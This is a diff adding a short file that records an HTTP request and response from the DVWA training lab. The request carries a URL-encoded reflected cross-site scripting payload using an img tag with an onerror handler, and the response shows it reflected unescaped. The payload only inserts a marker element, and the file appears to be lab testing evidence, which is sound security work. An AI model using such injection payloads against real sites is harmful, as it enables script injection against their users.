@@ -1,0 +1,15 @@
+HTTP Request
+```http
+GET /dvwa/vulnerabilities/xss_r/?name=%3Cimg%20src%3Dx%20onerror%3D%22document.body.insertAdjacentHTML%28%27beforeend%27%2C%27%3Cdiv%20id%3Dxssproof%3ERXSS%3C%2Fdiv%3E%27%29%22%3E&Submit=Submit HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+Cookie: [authenticated DVWA session; security=low]
+```
+
+HTTP Response
+```http
+HTTP/1.1 200 OK
+Content-Type: text/html;charset=utf-8
+...
+
+<pre>Hello <img src=x onerror="document.body.insertAdjacentHTML('beforeend','<div id=xssproof>RXSS</div>')"></pre>
+```
